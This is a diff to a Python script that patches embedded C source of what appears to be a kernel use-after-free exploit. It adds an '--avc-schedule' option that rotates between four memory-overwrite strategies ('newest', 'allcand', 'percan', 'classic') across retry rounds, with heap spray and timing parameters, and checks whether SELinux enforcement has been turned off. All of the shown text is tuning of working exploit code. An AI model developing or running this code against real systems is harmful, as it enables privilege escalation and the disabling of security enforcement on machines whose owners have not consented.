@@ -1532,6 +1532,8 @@ def main():
     _am_new = """    long patch_delay_ms = 30;
     long avc_mode = 0;   /* 0=newest, 1=allcand, 2=percan, 3=classic */
     long attempts = 4;
+    int avc_sched[32];
+    int avc_sched_n = 0;
     int cpu = 0;"""
     if text.count(_am_old) == 1:
         text = text.replace(_am_old, _am_new)
@@ -1546,6 +1548,37 @@ def main():
             else if (!strcmp(m, "allcand")) avc_mode = 1;
             else if (!strcmp(m, "percan")) avc_mode = 2;
             else if (!strcmp(m, "classic")) avc_mode = 3;
+        }
+        else if (!strcmp(argv[i], "--avc-schedule") && i + 1 < argc) {
+            char *sv = argv[++i];
+            char *pp = sv;
+            while (*pp && avc_sched_n < 32) {
+                char *cm = strchr(pp, ',');
+                size_t tl = cm ? (size_t)(cm - pp) : strlen(pp);
+                char tk[64];
+                if (tl >= sizeof(tk)) tl = sizeof(tk) - 1;
+                memcpy(tk, pp, tl);
+                tk[tl] = 0;
+                int md = -1;
+                long rp = 1;
+                char *cl = strchr(tk, ':');
+                if (cl) {
+                    *cl = 0;
+                    rp = atol(cl + 1);
+                    if (rp < 1) rp = 1;
+                    if (rp > 32) rp = 32;
+                }
+                if (!strcmp(tk, "newest")) md = 0;
+                else if (!strcmp(tk, "allcand")) md = 1;
+                else if (!strcmp(tk, "percan")) md = 2;
+                else if (!strcmp(tk, "classic")) md = 3;
+                if (md >= 0) {
+                    for (long rr = 0; rr < rp && avc_sched_n < 32; rr++)
+                        avc_sched[avc_sched_n++] = md;
+                }
+                if (!cm) break;
+                pp = cm + 1;
+            }
         }
         else if (!strcmp(argv[i], "--attempts") && i + 1 < argc)
             attempts = atol(argv[++i]);"""
@@ -1583,8 +1616,15 @@ def main():
          *   3 = classic (single node, upstream style) */
         {
             int rep_n = (int)(rb.ncand > 8 ? 8 : rb.ncand);
+            int cur_mode = avc_mode;
+            if (avc_sched_n > 0)
+                cur_mode = (round < avc_sched_n) ? avc_sched[round]
+                                                 : avc_sched[avc_sched_n - 1];
+            if (avc_sched_n > 0)
+                printf("[*] avc: hybrid round=%d cur_mode=%d (sched_n=%d)\n",
+                       round + 1, cur_mode, avc_sched_n);
 
-            if (avc_mode == 0) {
+            if (cur_mode == 0) {
                 int ci = rep_n - 1;
 
                 (void)direct_uaf_write(rb.cand[ci] + 28, spray_n,
@@ -1597,7 +1637,7 @@ def main():
                            ci, enf);
                     if (enf == 0) avc_ok = 1;
                 }
-            } else if (avc_mode == 1) {
+            } else if (cur_mode == 1) {
                 for (int ci = 0; ci < rep_n; ci++) {
                     (void)direct_uaf_write(rb.cand[ci] + 28, spray_n,
                                            spread_ms);
@@ -1610,7 +1650,7 @@ def main():
                            rep_n, enf);
                     if (enf == 0) avc_ok = 1;
                 }
-            } else if (avc_mode == 2) {
+            } else if (cur_mode == 2) {
                 for (int ci = rep_n - 1; ci >= 0 && !avc_ok; ci--) {
                     for (int t = 0; t < 2 && !avc_ok; t++) {
                         (void)direct_uaf_write(rb.cand[ci] + 28, spray_n,
